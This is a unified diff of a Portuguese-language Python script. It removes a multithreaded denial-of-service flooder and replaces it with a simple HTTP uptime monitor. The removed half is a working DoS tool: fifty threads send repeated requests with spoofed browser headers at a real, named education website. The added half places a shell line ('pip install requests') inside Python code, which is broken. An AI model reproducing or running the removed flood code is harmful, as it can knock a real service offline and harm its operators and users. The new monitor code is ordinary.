@@ -1,68 +1,94 @@
+pip install requests
 import requests
-import threading
 import time
-import sys
+import os
+from datetime import datetime
+from urllib.parse import urlparse
 
-# Configurações
-TARGET_URL = "https://www.sesieducacao.com.br/publico/"
-NUM_THREADS = 50  # Aumente este número para mais requisições por segundo (cuidado com o CPU do celular)
-REQUESTS_PER_THREAD = 1000  # Número de requisições por thread antes de parar (ou use -1 para infinito)
+INTERVALO = 5
+TIMEOUT = 8
 
-class DoSWorker(threading.Thread):
-    def __init__(self, thread_id, requests_count):
-        super().__init__()
-        self.thread_id = thread_id
-        self.requests_count = requests_count
-        self.running = True
+def limpar():
+    os.system("cls" if os.name == "nt" else "clear")
 
-    def run(self):
-        session = requests.Session()
-        # Headers simulados para parecer um navegador comum
-        headers = {
-            'User-Agent': 'Mozilla/5.0 (Linux; Android 13; Pixel 6) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Mobile Safari/537.36',
-            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8',
-            'Accept-Language': 'pt-BR,pt;q=0.9,en-US;q=0.8,en;q=0.7',
-            'Connection': 'keep-alive',
-        }
-        
-        count = 0
-        while self.running and (self.requests_count == -1 or count < self.requests_count):
-            try:
-                response = session.get(TARGET_URL, headers=headers, timeout=5)
-                count += 1
-                
-                # Opcional: Imprimir status a cada 100 requisições
-                if count % 100 == 0:
-                    print(f"[Thread {self.thread_id}] Requisições enviadas: {count}")
-                    
-            except Exception as e:
-                # Ignora erros de rede temporários
-                pass
-        
-        session.close()
-        print(f"[Thread {self.thread_id}] Finalizado. Total: {count}")
+def preparar_url(site):
+    site = site.strip()
 
-def start_dos():
-    print(f"Iniciando DoS contra {TARGET_URL}")
-    print(f"Threads: {NUM_THREADS}, Requisições por thread: {REQUESTS_PER_THREAD}")
-    print("Pressione Ctrl+C para parar.")
-    
-    threads = []
-    for i in range(NUM_THREADS):
-        t = DoSWorker(i, REQUESTS_PER_THREAD)
-        t.start()
-        threads.append(t)
-    
-    try:
-        while True:
-            time.sleep(1)
-    except KeyboardInterrupt:
-        print("\nParando...")
-        for t in threads:
-            t.running = False
-        for t in threads:
-            t.join()
-        print("Todas as threads encerradas.")
+    if not site.startswith(("http://", "https://")):
+        site = "https://" + site
+
+    parsed = urlparse(site)
+
+    if not parsed.hostname:
+        raise ValueError("Endereço inválido.")
+
+    return site
+
+def monitorar(url):
+    while True:
+        inicio = time.perf_counter()
+
+        try:
+            resposta = requests.get(
+                url,
+                timeout=TIMEOUT,
+                allow_redirects=True
+            )
+
+            latencia = (time.perf_counter() - inicio) * 1000
+
+            status = resposta.status_code
+            descricao = resposta.reason
+
+            if 200 <= status < 300:
+                estado = "ONLINE"
+            elif 300 <= status < 400:
+                estado = "REDIRECIONAMENTO"
+            elif 400 <= status < 500:
+                estado = "ERRO HTTP DO CLIENTE"
+            else:
+                estado = "ERRO HTTP DO SERVIDOR"
+
+            codigo = f"{status} - {descricao}"
+
+        except requests.exceptions.Timeout:
+            estado = "TIMEOUT"
+            codigo = "Sem resposta no tempo limite"
+            latencia = (time.perf_counter() - inicio) * 1000
+
+        except requests.exceptions.RequestException as erro:
+            estado = "FALHA DE CONEXÃO"
+            codigo = str(erro)[:55]
+            latencia = (time.perf_counter() - inicio) * 1000
+
+        limpar()
+
+        print("=" * 42)
+        print("          HTTP MONITOR v1.0")
+        print("=" * 42)
+        print(f"\nSITE: {url}")
+        print(f"ESTADO: {estado}")
+        print(f"HTTP: {codigo}")
+        print(f"LATÊNCIA: {latencia:.2f} ms")
+        print(f"ÚLTIMA VERIFICAÇÃO: {datetime.now():%H:%M:%S}")
+        print("\n" + "=" * 42)
+        print(f"Próxima verificação em {INTERVALO}s")
+        print("Pressione CTRL+C para sair.")
+
+        time.sleep(INTERVALO)
 
 if __name__ == "__main__":
-    start_dos()
+    try:
+        site = input("Digite o site (ex: google.com.br): ")
+        url = preparar_url(site)
+
+        print("\nIniciando monitoramento...")
+        time.sleep(1)
+
+        monitorar(url)
+
+    except KeyboardInterrupt:
+        print("\nMonitoramento encerrado.")
+
+    except ValueError as erro:
+        print(f"\nErro: {erro}")
